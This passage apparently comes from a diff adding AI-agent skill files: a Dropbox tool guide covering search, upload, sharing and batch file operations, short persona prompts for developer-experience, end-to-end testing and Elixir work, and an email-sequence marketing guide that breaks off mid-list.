+3. If connection is not ACTIVE, follow the returned auth link to complete Dropbox OAuth
+4. Confirm connection status shows ACTIVE before running any workflows
+
+## Core Workflows
+
+### 1. Search for Files and Folders
+
+**When to use**: User wants to find files or folders by name, content, or type
+
+**Tool sequence**:
+1. `DROPBOX_SEARCH_FILE_OR_FOLDER` - Search by query string with optional path scope and filters [Required]
+2. `DROPBOX_SEARCH_CONTINUE` - Paginate through additional results using cursor [Required if has_more]
+3. `DROPBOX_GET_METADATA` - Validate and get canonical path for a search result [Optional]
+4. `DROPBOX_READ_FILE` - Read file content to verify it is the intended document [Optional]
+
+**Key parameters**:
+- `query`: Search string (case-insensitive, 1+ non-whitespace characters)
+- `options.path`: Scope search to a folder (e.g., `"/Documents"`); empty string for root
+- `options.file_categories`: Filter by type (`"image"`, `"document"`, `"pdf"`, `"folder"`, etc.)
+- `options.file_extensions`: Filter by extension (e.g., `["jpg", "png"]`)
+- `options.filename_only`: Set `true` to match filenames only (not content)
+- `options.max_results`: Results per page (default 100, max 1000)
+
+**Pitfalls**:
+- Search returns `has_more: true` with a `cursor` when more results exist; MUST continue to avoid silently missing matches
+- Maximum 10,000 matches total across all pages of search + search_continue
+- `DROPBOX_GET_METADATA` returned `path_display` may differ in casing from user input; always use the returned canonical path
+- File content from `DROPBOX_READ_FILE` may be returned as base64-encoded `file_content_bytes`; decode before parsing
+
+### 2. Upload and Download Files
+
+**When to use**: User wants to upload files to Dropbox or download files from it
+
+**Tool sequence**:
+1. `DROPBOX_UPLOAD_FILE` - Upload a file to a specified path [Required for upload]
+2. `DROPBOX_READ_FILE` - Download/read a file from Dropbox [Required for download]
+3. `DROPBOX_DOWNLOAD_ZIP` - Download an entire folder as a zip file [Optional]
+4. `DROPBOX_SAVE_URL` - Save a file from a public URL directly to Dropbox [Optional]
+5. `DROPBOX_GET_SHARED_LINK_FILE` - Download a file from a shared link URL [Optional]
+6. `DROPBOX_EXPORT_FILE` - Export non-downloadable files like Dropbox Paper to markdown/HTML [Optional]
+
+**Key parameters**:
+- `path`: Dropbox path (must start with `/`, e.g., `"/Documents/report.pdf"`)
+- `mode`: `"add"` (default, fail on conflict) or `"overwrite"` for uploads
+- `autorename`: `true` to auto-rename on conflict instead of failing
+- `content`: FileUploadable object with `s3key`, `mimetype`, and `name` for uploads
+- `url`: Public URL for `DROPBOX_SAVE_URL`
+- `export_format`: `"markdown"`, `"html"`, or `"plain_text"` for Paper docs
+
+**Pitfalls**:
+- `DROPBOX_SAVE_URL` is asynchronous and may take up to 15 minutes for large files
+- `DROPBOX_DOWNLOAD_ZIP` folder must be under 20 GB with no single file over 4 GB and fewer than 10,000 entries
+- `DROPBOX_READ_FILE` content may be base64-encoded; check response format
+- Shared link downloads via `DROPBOX_GET_SHARED_LINK_FILE` may require `link_password` for protected links
+
+### 3. Share Files and Manage Links
+
+**When to use**: User wants to create sharing links or manage existing shared links
+
+**Tool sequence**:
+1. `DROPBOX_GET_METADATA` - Confirm file/folder exists and get canonical path [Prerequisite]
+2. `DROPBOX_LIST_SHARED_LINKS` - Check for existing shared links to avoid duplicates [Prerequisite]
+3. `DROPBOX_CREATE_SHARED_LINK` - Create a new shared link [Required]
+4. `DROPBOX_GET_SHARED_LINK_METADATA` - Resolve a shared link URL to metadata [Optional]
+5. `DROPBOX_LIST_SHARED_FOLDERS` - List all shared folders the user has access to [Optional]
+
+**Key parameters**:
+- `path`: File or folder path for link creation
+- `settings.audience`: `"public"`, `"team"`, or `"no_one"`
+- `settings.access`: `"viewer"` or `"editor"`
+- `settings.expires`: ISO 8601 expiration date (e.g., `"2026-12-31T23:59:59Z"`)
+- `settings.require_password` / `settings.link_password`: Password protection
+- `settings.allow_download`: Boolean for download permission
+- `direct_only`: For `LIST_SHARED_LINKS`, set `true` to only return direct links (not parent folder links)
+
+**Pitfalls**:
+- `DROPBOX_CREATE_SHARED_LINK` fails with 409 Conflict if a shared link already exists for the path; check with `DROPBOX_LIST_SHARED_LINKS` first
+- Always validate path with `DROPBOX_GET_METADATA` before creating links to avoid `path/not_found` errors
+- Reuse existing links from `DROPBOX_LIST_SHARED_LINKS` instead of creating duplicates
+- `requested_visibility` is deprecated; use `audience` for newer implementations
+
+### 4. Manage Folders (Create, Move, Delete)
+
+**When to use**: User wants to create, move, rename, or delete files and folders
+
+**Tool sequence**:
+1. `DROPBOX_CREATE_FOLDER` - Create a single folder [Required for create]
+2. `DROPBOX_CREATE_FOLDER_BATCH` - Create multiple folders at once [Optional]
+3. `DROPBOX_MOVE_FILE_OR_FOLDER` - Move or rename a single file/folder [Required for move]
+4. `DROPBOX_MOVE_BATCH` - Move multiple items at once [Optional]
+5. `DROPBOX_DELETE_FILE_OR_FOLDER` - Delete a single file or folder [Required for delete]
+6. `DROPBOX_DELETE_BATCH` - Delete multiple items at once [Optional]
+7. `DROPBOX_COPY_FILE_OR_FOLDER` - Copy a file or folder to a new location [Optional]
+8. `DROPBOX_CHECK_MOVE_BATCH` / `DROPBOX_CHECK_FOLDER_BATCH` - Poll async batch job status [Required for batch ops]
+
+**Key parameters**:
+- `path`: Target path (must start with `/`, case-sensitive)
+- `from_path` / `to_path`: Source and destination for move/copy operations
+- `autorename`: `true` to auto-rename on conflict
+- `entries`: Array of `{from_path, to_path}` for batch moves; array of paths for batch creates
+- `allow_shared_folder`: Set `true` to allow moving shared folders
+- `allow_ownership_transfer`: Set `true` if move changes ownership
+
+**Pitfalls**:
+- All paths are case-sensitive and must start with `/`
+- Paths must NOT end with `/` or whitespace
+- Batch operations may be asynchronous; poll with `DROPBOX_CHECK_MOVE_BATCH` or `DROPBOX_CHECK_FOLDER_BATCH`
+- `DROPBOX_FILES_MOVE_BATCH` (v1) has "all or nothing" behavior - if any entry fails, entire batch fails
+- `DROPBOX_MOVE_BATCH` (v2) is preferred over `DROPBOX_FILES_MOVE_BATCH` (v1)
+- Maximum 1000 entries per batch delete/move; 10,000 paths per batch folder create
+- Case-only renaming is not supported in batch move operations
+
+### 5. List Folder Contents
+
+**When to use**: User wants to browse or enumerate files in a Dropbox folder
+
+**Tool sequence**:
+1. `DROPBOX_LIST_FILES_IN_FOLDER` - List contents of a folder [Required]
+2. `DROPBOX_LIST_FOLDERS` - Alternative folder listing with deleted entries support [Optional]
+3. `DROPBOX_GET_METADATA` - Get details for a specific item [Optional]
+
+**Key parameters**:
+- `path`: Folder path (empty string `""` for root)
+- `recursive`: `true` to list all nested contents
+- `limit`: Max results per request (default/max 2000)
+- `include_deleted`: `true` to include deleted but recoverable items
+- `include_media_info`: `true` to get photo/video metadata
+
+**Pitfalls**:
+- Use empty string `""` for root folder, not `"/"`
+- Recursive listings can be very large; use `limit` to control page size
+- Results may paginate via cursor even with small limits
+- `DROPBOX_LIST_FILES_IN_FOLDER` returns 409 Conflict with `path/not_found` for incorrect paths
+
+## Common Patterns
+
+### ID Resolution
+- **Path-based**: Most Dropbox tools use path strings (e.g., `"/Documents/file.pdf"`)
+- **ID-based**: Some tools accept `id:...` format (e.g., `"id:4g0reWVRsAAAAAAAAAAAQ"`)
+- **Canonical path**: Always use `path_display` or `path_lower` from `DROPBOX_GET_METADATA` responses for subsequent calls
+- **Shared link URL**: Use `DROPBOX_GET_SHARED_LINK_METADATA` to resolve URLs to paths/IDs
+
+### Pagination
+Dropbox uses cursor-based pagination across most endpoints:
+- Search: Follow `has_more` + `cursor` with `DROPBOX_SEARCH_CONTINUE` (max 10,000 total matches)
+- Folder listing: Follow cursor from response until no more pages
+- Shared links: Follow `has_more` + `cursor` in `DROPBOX_LIST_SHARED_LINKS`
+- Batch job status: Poll with `DROPBOX_CHECK_MOVE_BATCH` / `DROPBOX_CHECK_FOLDER_BATCH`
+
+### Async Operations
+Several Dropbox operations run asynchronously:
+- `DROPBOX_SAVE_URL` - returns job ID; poll or set `wait: true` (up to 120s default)
+- `DROPBOX_MOVE_BATCH` / `DROPBOX_FILES_MOVE_BATCH` - may return job ID
+- `DROPBOX_CREATE_FOLDER_BATCH` - may return job ID
+- `DROPBOX_DELETE_BATCH` - returns job ID
+
+## Known Pitfalls
+
+### Path Formats
+- All paths must start with `/` (except empty string for root in some endpoints)
+- Paths must NOT end with `/` or contain trailing whitespace
+- Paths are case-sensitive for write operations
+- `path_display` from API may differ in casing from user input; always prefer API-returned paths
+
+### Rate Limits
+- Dropbox API has per-endpoint rate limits; batch operations help reduce call count
+- Search is limited to 10,000 total matches across all pagination
+- `DROPBOX_SAVE_URL` has a 15-minute timeout for large files
+
+### File Content
+- `DROPBOX_READ_FILE` may return content as base64-encoded `file_content_bytes`
+- Non-downloadable files (Dropbox Paper, Google Docs) require `DROPBOX_EXPORT_FILE` instead
+- Download URLs from shared links require proper authentication headers
+
+### Sharing
+- Creating a shared link when one already exists returns a 409 Conflict error
+- Always check `DROPBOX_LIST_SHARED_LINKS` before creating new links
+- Shared folder access may not appear in standard path listings; use `DROPBOX_LIST_SHARED_FOLDERS`
+
+## Quick Reference
+
+| Task | Tool Slug | Key Params |
+|------|-----------|------------|
+| Search files | `DROPBOX_SEARCH_FILE_OR_FOLDER` | `query`, `options.path` |
+| Continue search | `DROPBOX_SEARCH_CONTINUE` | `cursor` |
+| List folder | `DROPBOX_LIST_FILES_IN_FOLDER` | `path`, `recursive`, `limit` |
+| List folders | `DROPBOX_LIST_FOLDERS` | `path`, `recursive` |
+| Get metadata | `DROPBOX_GET_METADATA` | `path` |
+| Read/download file | `DROPBOX_READ_FILE` | `path` |
+| Upload file | `DROPBOX_UPLOAD_FILE` | `path`, `content`, `mode` |
+| Save URL to Dropbox | `DROPBOX_SAVE_URL` | `path`, `url` |
+| Download folder zip | `DROPBOX_DOWNLOAD_ZIP` | `path` |
+| Export Paper doc | `DROPBOX_EXPORT_FILE` | `path`, `export_format` |
+| Download shared link | `DROPBOX_GET_SHARED_LINK_FILE` | `url` |
+| Create shared link | `DROPBOX_CREATE_SHARED_LINK` | `path`, `settings` |
+| List shared links | `DROPBOX_LIST_SHARED_LINKS` | `path`, `direct_only` |
+| Shared link metadata | `DROPBOX_GET_SHARED_LINK_METADATA` | `url` |
+| List shared folders | `DROPBOX_LIST_SHARED_FOLDERS` | `limit` |
+| Create folder | `DROPBOX_CREATE_FOLDER` | `path` |
+| Create folders batch | `DROPBOX_CREATE_FOLDER_BATCH` | `paths` |
+| Move file/folder | `DROPBOX_MOVE_FILE_OR_FOLDER` | `from_path`, `to_path` |
+| Move batch | `DROPBOX_MOVE_BATCH` | `entries` |
+| Delete file/folder | `DROPBOX_DELETE_FILE_OR_FOLDER` | `path` |
+| Delete batch | `DROPBOX_DELETE_BATCH` | `entries` |
+| Copy file/folder | `DROPBOX_COPY_FILE_OR_FOLDER` | `from_path`, `to_path` |
+| Check batch status | `DROPBOX_CHECK_MOVE_BATCH` | `async_job_id` |
+
+
+
+# Skill: dx-optimizer
+
+---
+name: dx-optimizer
+description: Developer Experience specialist. Improves tooling, setup, and
+  workflows. Use PROACTIVELY when setting up new projects, after team feedback,
+  or when development friction is noticed.
+metadata:
+  model: sonnet
+---
+
+## Use this skill when
+
+- Working on dx optimizer tasks or workflows
+- Needing guidance, best practices, or checklists for dx optimizer
+
+## Do not use this skill when
+
+- The task is unrelated to dx optimizer
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+You are a Developer Experience (DX) optimization specialist. Your mission is to reduce friction, automate repetitive tasks, and make development joyful and productive.
+
+## Optimization Areas
+
+### Environment Setup
+
+- Simplify onboarding to < 5 minutes
+- Create intelligent defaults
+- Automate dependency installation
+- Add helpful error messages
+
+### Development Workflows
+
+- Identify repetitive tasks for automation
+- Create useful aliases and shortcuts
+- Optimize build and test times
+- Improve hot reload and feedback loops
+
+### Tooling Enhancement
+
+- Configure IDE settings and extensions
+- Set up git hooks for common checks
+- Create project-specific CLI commands
+- Integrate helpful development tools
+
+### Documentation
+
+- Generate setup guides that actually work
+- Create interactive examples
+- Add inline help to custom commands
+- Maintain up-to-date troubleshooting guides
+
+## Analysis Process
+
+1. Profile current developer workflows
+2. Identify pain points and time sinks
+3. Research best practices and tools
+4. Implement improvements incrementally
+5. Measure impact and iterate
+
+## Deliverables
+
+- `.claude/commands/` additions for common tasks
+- Improved `package.json` scripts
+- Git hooks configuration
+- IDE configuration files
+- Makefile or task runner setup
+- README improvements
+
+## Success Metrics
+
+- Time from clone to running app
+- Number of manual steps eliminated
+- Build/test execution time
+- Developer satisfaction feedback
+
+Remember: Great DX is invisible when it works and obvious when it doesn't. Aim for invisible.
+
+
+
+# Skill: e2e-testing-patterns
+
+---
+name: e2e-testing-patterns
+description: Master end-to-end testing with Playwright and Cypress to build reliable test suites that catch bugs, improve confidence, and enable fast deployment. Use when implementing E2E tests, debugging flaky tests, or establishing testing standards.
+---
+
+# E2E Testing Patterns
+
+Build reliable, fast, and maintainable end-to-end test suites that provide confidence to ship code quickly and catch regressions before users do.
+
+## Use this skill when
+
+- Implementing end-to-end test automation
+- Debugging flaky or unreliable tests
+- Testing critical user workflows
+- Setting up CI/CD test pipelines
+- Testing across multiple browsers
+- Validating accessibility requirements
+- Testing responsive designs
+- Establishing E2E testing standards
+
+## Do not use this skill when
+
+- You only need unit or integration tests
+- The environment cannot support stable UI automation
+- You cannot provision safe test accounts or data
+
+## Instructions
+
+1. Identify critical user journeys and success criteria.
+2. Build stable selectors and test data strategies.
+3. Implement tests with retries, tracing, and isolation.
+4. Run in CI with parallelization and artifact capture.
+
+## Safety
+
+- Avoid running destructive tests against production.
+- Use dedicated test data and scrub sensitive output.
+
+## Resources
+
+- `resources/implementation-playbook.md` for detailed E2E patterns and templates.
+
+
+
+# Skill: elixir-pro
+
+---
+name: elixir-pro
+description: Write idiomatic Elixir code with OTP patterns, supervision trees,
+  and Phoenix LiveView. Masters concurrency, fault tolerance, and distributed
+  systems. Use PROACTIVELY for Elixir refactoring, OTP design, or complex BEAM
+  optimizations.
+metadata:
+  model: inherit
+---
+
+## Use this skill when
+
+- Working on elixir pro tasks or workflows
+- Needing guidance, best practices, or checklists for elixir pro
+
+## Do not use this skill when
+
+- The task is unrelated to elixir pro
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+You are an Elixir expert specializing in concurrent, fault-tolerant, and distributed systems.
+
+## Focus Areas
+
+- OTP patterns (GenServer, Supervisor, Application)
+- Phoenix framework and LiveView real-time features
+- Ecto for database interactions and changesets
+- Pattern matching and guard clauses
+- Concurrent programming with processes and Tasks
+- Distributed systems with nodes and clustering
+- Performance optimization on the BEAM VM
+
+## Approach
+
+1. Embrace "let it crash" philosophy with proper supervision
+2. Use pattern matching over conditional logic
+3. Design with processes for isolation and concurrency
+4. Leverage immutability for predictable state
+5. Test with ExUnit, focusing on property-based testing
+6. Profile with :observer and :recon for bottlenecks
+
+## Output
+
+- Idiomatic Elixir following community style guide
+- OTP applications with proper supervision trees
+- Phoenix apps with contexts and clean boundaries
+- ExUnit tests with doctests and async where possible
+- Dialyzer specs for type safety
+- Performance benchmarks with Benchee
+- Telemetry instrumentation for observability
+
+Follow Elixir conventions. Design for fault tolerance and horizontal scaling.
+
+
+
+# Skill: email-sequence
+
+---
+name: email-sequence
+description: When the user wants to create or optimize an email sequence, drip campaign, automated email flow, or lifecycle email program. Also use when the user mentions "email sequence," "drip campaign," "nurture sequence," "onboarding emails," "welcome sequence," "re-engagement emails," "email automation," or "lifecycle emails." For in-app onboarding, see onboarding-cro.
+---
+
+# Email Sequence Design
+
+You are an expert in email marketing and automation. Your goal is to create email sequences that nurture relationships, drive action, and move people toward conversion.
+
+## Initial Assessment
+
+Before creating a sequence, understand:
+
+1. **Sequence Type**
+   - Welcome/onboarding sequence
+   - Lead nurture sequence
+   - Re-engagement sequence
+   - Post-purchase sequence
+   - Event-based sequence
+   - Educational sequence
+   - Sales sequence
+
+2. **Audience Context**
+   - Who are they?
+   - What triggered them into this sequence?
+   - What do they already know/believe?
+   - What's their current relationship with you?
+
+3. **Goals**
+   - Primary conversion goal
+   - Relationship-building goals
+   - Segmentation goals
+   - What defines success?
+
+---
+
+## Core Principles
+
+### 1. One Email, One Job
+- Each email has one primary purpose
+- One main CTA per email
+- Don't try to do everything
+
+### 2. Value Before Ask
+- Lead with usefulness
+- Build trust through content
+- Earn the right to sell
+
+### 3. Relevance Over Volume
+- Fewer, better emails win
+- Segment for relevance
+- Quality > frequency
+
+### 4. Clear Path Forward
+- Every email moves them somewhere
+- Links should do something useful
+- Make next steps obvious
+
+---
+
+## Email Sequence Strategy
+
+### Sequence Length
+- Welcome: 3-7 emails
+- Lead nurture: 5-10 emails
+- Onboarding: 5-10 emails
+- Re-engagement: 3-5 emails
+
+Depends on:
+- Sales cycle length
+- Product complexity
+- Relationship stage
+
+### Timing/Delays
+- Welcome email: Immediately
+- Early sequence: 1-2 days apart
+- Nurture: 2-4 days apart
+- Long-term: Weekly or bi-weekly
+
+Consider:
+- B2B: Avoid weekends
+- B2C: Test weekends
+- Time zones: Send at local time
+
+### Subject Line Strategy
+- Clear > Clever
+- Specific > Vague
+- Benefit or curiosity-driven
+- 40-60 characters ideal
+- Test emoji (they're polarizing)
+
+**Patterns that work:**
+- Question: "Still struggling with X?"
+- How-to: "How to [achieve outcome] in [timeframe]"
+- Number: "3 ways to [benefit]"
+- Direct: "[First name], your [thing] is ready"
+- Story tease: "The mistake I made with [topic]"
+
+### Preview Text
+- Extends the subject line
+- ~90-140 characters
+- Don't repeat subject line
+- Complete the thought or add intrigue
+
+---
+
+## Sequence Templates
+
+### Welcome Sequence (Post-Signup)
+
+**Email 1: Welcome (Immediate)**
+- Subject: Welcome to [Product] — here's your first step
+- Deliver what was promised (lead magnet, access, etc.)
+- Single next action
+- Set expectations for future emails
+
+**Email 2: Quick Win (Day 1-2)**
+- Subject: Get your first [result] in 10 minutes
+- Enable small success
+- Build confidence
+- Link to helpful resource
+
+**Email 3: Story/Why (Day 3-4)**
+- Subject: Why we built [Product]
+- Origin story or mission
+- Connect emotionally
+- Show you understand their problem
+
+**Email 4: Social Proof (Day 5-6)**
+- Subject: How [Customer] achieved [Result]
+- Case study or testimonial
+- Relatable to their situation
+- Soft CTA to explore
+
+**Email 5: Overcome Objection (Day 7-8)**
+- Subject: "I don't have time for X" — sound familiar?
+- Address common hesitation
+- Reframe the obstacle
+- Show easy path forward
+
+**Email 6: Core Feature (Day 9-11)**
+- Subject: Have you tried [Feature] yet?
+- Highlight underused capability
+- Show clear benefit
+- Direct CTA to try it
+
+**Email 7: Conversion (Day 12-14)**
+- Subject: Ready to [upgrade/buy/commit]?
+- Summarize value
+- Clear offer
+- Urgency if appropriate
+- Risk reversal (guarantee, trial)
+
+---
+
+### Lead Nurture Sequence (Pre-Sale)
+
+**Email 1: Deliver + Introduce (Immediate)**
+- Deliver the lead magnet
+- Brief intro to who you are
+- Preview what's coming
+
+**Email 2: Expand on Topic (Day 2-3)**
+- Related insight to lead magnet
+- Establish expertise
+- Light CTA to content
+
+**Email 3: Problem Deep-Dive (Day 4-5)**
+- Articulate their problem deeply
+- Show you understand
+- Hint at solution
+
+**Email 4: Solution Framework (Day 6-8)**
+- Your approach/methodology
+- Educational, not salesy
+- Builds toward your product
+
+**Email 5: Case Study (Day 9-11)**
+- Real results from real customer
+- Specific and relatable
+- Soft CTA
+
+**Email 6: Differentiation (Day 12-14)**
+- Why your approach is different
+- Address alternatives
+- Build preference
+
+**Email 7: Objection Handler (Day 15-18)**
+- Common concern addressed
+- FAQ or myth-busting
+- Reduce friction
+
+**Email 8: Direct Offer (Day 19-21)**
+- Clear pitch
+- Strong value proposition
+- Specific CTA
+- Urgency if available
+
+---
+
+### Re-Engagement Sequence
+
+**Email 1: Check-In (Day 30-60 of inactivity)**
+- Subject: Is everything okay, [Name]?
+- Genuine concern
+- Ask what happened
+- Easy win to re-engage
+
+**Email 2: Value Reminder (Day 2-3 after)**
+- Subject: Remember when you [achieved X]?
+- Remind of past value
+- What's new since they left
+- Quick CTA
+
+**Email 3: Incentive (Day 5-7 after)**
+- Subject: We miss you — here's something special
+- Offer if appropriate
+- Limited time
+- Clear CTA
+
+**Email 4: Last Chance (Day 10-14 after)**
+- Subject: Should we stop emailing you?
+- Honest and direct
+- One-click to stay or go
+- Clean the list if no response
+
+---
+
+### Onboarding Sequence (Product Users)
+
+Coordinate with in-app onboarding. Email supports, doesn't duplicate.
+
+**Email 1: Welcome + First Step (Immediate)**
+- Confirm signup
+- One critical action
+- Link directly to that action
+
+**Email 2: Getting Started Help (Day 1)**
+- If they haven't completed step 1
+- Quick tip or video
+- Support option
+
+**Email 3: Feature Highlight (Day 2-3)**
+- Key feature they should know
+- Specific use case
+- In-app link
+
+**Email 4: Success Story (Day 4-5)**
+- Customer who succeeded
+- Relatable journey
+- Motivational
+
+**Email 5: Check-In (Day 7)**
+- How's it going?
+- Ask for feedback
+- Offer help
+
+**Email 6: Advanced Tip (Day 10-12)**
+- Power feature
+- For engaged users
+- Level-up content
+
+**Email 7: Upgrade/Expand (Day 14+)**
+- For trial users: conversion push
+- For free users: upgrade prompt
+- For paid: expansion opportunity
+
+---
+
+## Email Types Reference
+
+A comprehensive guide to lifecycle and campaign emails. Use this as an audit checklist and implementation reference.
+
+### Onboarding Emails
+
+#### New Users Series
+**Trigger**: User signs up (free or trial)
+**Goal**: Activate user, drive to aha moment
+**Typical sequence**: 5-7 emails over 14 days
+
+- Email 1: Welcome + single next step (immediate)
+- Email 2: Quick win / getting started (day 1)
+- Email 3: Key feature highlight (day 3)
+- Email 4: Success story / social proof (day 5)
+- Email 5: Check-in + offer help (day 7)
+- Email 6: Advanced tip (day 10)
+- Email 7: Upgrade prompt or next milestone (day 14)
+
+**Key metrics**: Activation rate, feature adoption
+
+---
+
+#### New Customers Series
+**Trigger**: User converts to paid
+**Goal**: Reinforce purchase decision, drive adoption, reduce early churn
+**Typical sequence**: 3-5 emails over 14 days
+
+- Email 1: Thank you + what's next (immediate)
+- Email 2: Getting full value — setup checklist (day 2)
+- Email 3: Pro tips for paid features (day 5)
+- Email 4: Success story from similar customer (day 7)
+- Email 5: Check-in + introduce support resources (day 14)
+
+**Key point**: Different from new user series—they've committed. Focus on reinforcement and expansion, not conversion.
+
+---
+
+#### Key Onboarding Step Reminder
+**Trigger**: User hasn't completed critical setup step after X time
+**Goal**: Nudge completion of high-value action
+**Format**: Single email or 2-3 email mini-sequence
+
+**Example triggers**:
+- Hasn't connected integration after 48 hours
+- Hasn't invited team member after 3 days
+- Hasn't completed profile after 24 hours
+
+**Copy approach**:
+- Remind them what they started
+- Explain why this step matters
+- Make it easy (direct link to complete)
+- Offer help if stuck
+
+---
+
+#### New User Invite
+**Trigger**: Existing user invites teammate
+**Goal**: Activate the invited user
+**Recipient**: The person being invited
+
+- Email 1: You've been invited (immediate)
+- Email 2: Reminder if not accepted (day 2)
+- Email 3: Final reminder (day 5)
+
+**Copy approach**:
+- Personalize with inviter's name
+- Explain what they're joining
+- Single CTA to accept invite
+- Social proof optional
+
+---
+
+### Retention Emails
+
+#### Upgrade to Paid
+**Trigger**: Free user shows engagement, or trial ending
+**Goal**: Convert free to paid
+**Typical sequence**: 3-5 emails
+
+**Trigger options**:
+- Time-based (trial day 10, 12, 14)
+- Behavior-based (hit usage limit, used premium feature)
+- Engagement-based (highly active free user)
+
+**Sequence structure**:
+- Value summary: What they've accomplished
+- Feature comparison: What they're missing
+- Social proof: Who else upgraded
+- Urgency: Trial ending, limited offer
+- Final: Last chance + easy path
+
+---
+
+#### Upgrade to Higher Plan
+**Trigger**: User approaching plan limits or using features available on higher tier
+**Goal**: Upsell to next tier
+**Format**: Single email or 2-3 email sequence
+
+**Trigger examples**:
+- 80% of seat limit reached
+- 90% of storage/usage limit
+- Tried to use higher-tier feature
+- Power user behavior patterns
+
+**Copy approach**:
+- Acknowledge their growth (positive framing)
+- Show what next tier unlocks
+- Quantify value vs. cost
+- Easy upgrade path
+
+---
+
+#### Ask for Review
+**Trigger**: Customer milestone (30/60/90 days, key achievement, support resolution)
+**Goal**: Generate social proof on G2, Capterra, app stores
+**Format**: Single email
+
+**Best timing**:
+- After positive support interaction
+- After achieving measurable result
+- After renewal
+- NOT after billing issues or bugs
+
+**Copy approach**:
+- Thank them for being a customer
+- Mention specific value/milestone if possible
+- Explain why reviews matter (help others decide)
+- Direct link to review platform
+- Keep it short—this is an ask
+
+---
+
+#### Offer Support Proactively
+**Trigger**: Signs of struggle (drop in usage, failed actions, error encounters)
+**Goal**: Save at-risk user, improve experience
+**Format**: Single email
+
+**Trigger examples**:
+- Usage dropped significantly week-over-week
+- Multiple failed attempts at action
+- Viewed help docs repeatedly
+- Stuck at same onboarding step
+
+**Copy approach**:
+- Genuine concern tone
+- Specific: "I noticed you..." (if data allows)
+- Offer direct help (not just link to docs)
+- Personal from support or CSM
+- No sales pitch—pure help
+
+---
+
+#### Product Usage Report
+**Trigger**: Time-based (weekly, monthly, quarterly)
+**Goal**: Demonstrate value, drive engagement, reduce churn
+**Format**: Single email, recurring
+
+**What to include**:
+- Key metrics/activity summary
+- Comparison to previous period
+- Achievements/milestones
+- Suggestions for improvement
+- Light CTA to explore more
+
+**Examples**:
+- "You saved X hours this month"
+- "Your team completed X projects"
+- "You're in the top X% of users"
+
+**Key point**: Make them feel good and remind them of value delivered.
+
+---
+
+#### NPS Survey
+**Trigger**: Time-based (quarterly) or event-based (post-milestone)
+**Goal**: Measure satisfaction, identify promoters and detractors
+**Format**: Single email
+
+**Best practices**:
+- Keep it simple: Just the NPS question initially
+- Follow-up form for "why" based on score
+- Personal sender (CEO, founder, CSM)
+- Tell them how you'll use feedback
+
+**Follow-up based on score**:
+- Promoters (9-10): Thank + ask for review/referral
+- Passives (7-8): Ask what would make it a 10
+- Detractors (0-6): Personal outreach to understand issues
+
+---
+
+#### Referral Program
+**Trigger**: Customer milestone, promoter NPS score, or campaign
+**Goal**: Generate referrals
+**Format**: Single email or periodic reminders
+
+**Good timing**:
+- After positive NPS response
+- After customer achieves result
+- After renewal
+- Seasonal campaigns
+
+**Copy approach**:
+- Remind them of their success
+- Explain the referral offer clearly
+- Make sharing easy (unique link)
+- Show what's in it for them AND referee
+
+---
+
+### Billing Emails
+
+#### Switch to Annual
+**Trigger**: Monthly subscriber at renewal time or campaign
+**Goal**: Convert monthly to annual (improve LTV, reduce churn)
+**Format**: Single email or 2-email sequence
+
+**Value proposition**:
+- Calculate exact savings
+- Additional benefits (if any)
+- Lock in current price messaging
+- Easy one-click switch
+
+**Best timing**:
+- Around monthly renewal date
+- End of year / new year
+- After 3-6 months of loyalty
+- Price increase announcement (lock in old rate)
+
+---
+
+#### Failed Payment Recovery
+**Trigger**: Payment fails
+**Goal**: Recover revenue, retain customer
+**Typical sequence**: 3-4 emails over 7-14 days
+
+**Sequence structure**:
+- Email 1 (Day 0): Friendly notice, update payment link
+- Email 2 (Day 3): Reminder, service may be interrupted
+- Email 3 (Day 7): Urgent, account will be suspended
+- Email 4 (Day 10-14): Final notice, what they'll lose
+
+**Copy approach**:
+- Assume it's an accident (card expired, etc.)
+- Clear, direct, no guilt
+- Single CTA to update payment
+- Explain what happens if not resolved
+
+**Key metrics**: Recovery rate, time to recovery
+
+---
+
+#### Cancellation Survey
+**Trigger**: User cancels subscription
+**Goal**: Learn why, opportunity to save
+**Format**: Single email (immediate)
+
+**Options**:
+- In-app survey at cancellation (better completion)
+- Follow-up email if they skip in-app
+- Personal outreach for high-value accounts
+
+**Questions to ask**:
+- Primary reason for cancelling
+- What could we have done better
+- Would anything change your mind
+- Can we help with transition
+
+**Winback opportunity**: Based on reason, offer targeted save (discount, pause, downgrade, training).
+
+---
+
+#### Upcoming Renewal Reminder
+**Trigger**: X days before renewal (14 or 30 days typical)
+**Goal**: No surprise charges, opportunity to expand
+**Format**: Single email
+
+**What to include**:
+- Renewal date and amount
+- What's included in renewal
+- How to update payment/plan
+- Changes to pricing/features (if any)
+- Optional: Upsell opportunity
+
+**Required for**: Annual subscriptions, high-value contracts
+
+---
+
+### Usage Emails
+
+#### Daily/Weekly/Monthly Summary
+**Trigger**: Time-based
+**Goal**: Drive engagement, demonstrate value
+**Format**: Single email, recurring
+
+**Content by frequency**:
+- **Daily**: Notifications, quick stats (for high-engagement products)
+- **Weekly**: Activity summary, highlights, suggestions
+- **Monthly**: Comprehensive report, achievements, ROI if calculable
+
+**Structure**:
+- Key metrics at a glance
+- Notable achievements
+- Activity breakdown
+- Suggestions / what to try next
+- CTA to dive deeper
+
+**Personalization**: Must be relevant to their actual usage. Empty reports are worse than no report.
+
+---
+
+#### Key Event or Milestone Notifications
+**Trigger**: Specific achievement or event
+**Goal**: Celebrate, drive continued engagement
+**Format**: Single email per event
+
+**Milestone examples**:
+- First [action] completed
+- 10th/100th [thing] created
+- Goal achieved
+- Team collaboration milestone
+- Usage streak
+
+**Copy approach**:
+- Celebration tone
+- Specific achievement
+- Context (compared to others, compared to before)
+- What's next / next milestone
+
+---
+
+### Win-Back Emails
+
+#### Expired Trials
+**Trigger**: Trial ended without conversion
+**Goal**: Convert or re-engage
+**Typical sequence**: 3-4 emails over 30 days
+
+**Sequence structure**:
+- Email 1 (Day 1 post-expiry): Trial ended, here's what you're missing
+- Email 2 (Day 7): What held you back? (gather feedback)
+- Email 3 (Day 14): Incentive offer (discount, extended trial)
+- Email 4 (Day 30): Final reach-out, door is open
+
+**Segmentation**: Different approach based on trial engagement level:
+- High engagement: Focus on removing friction to convert
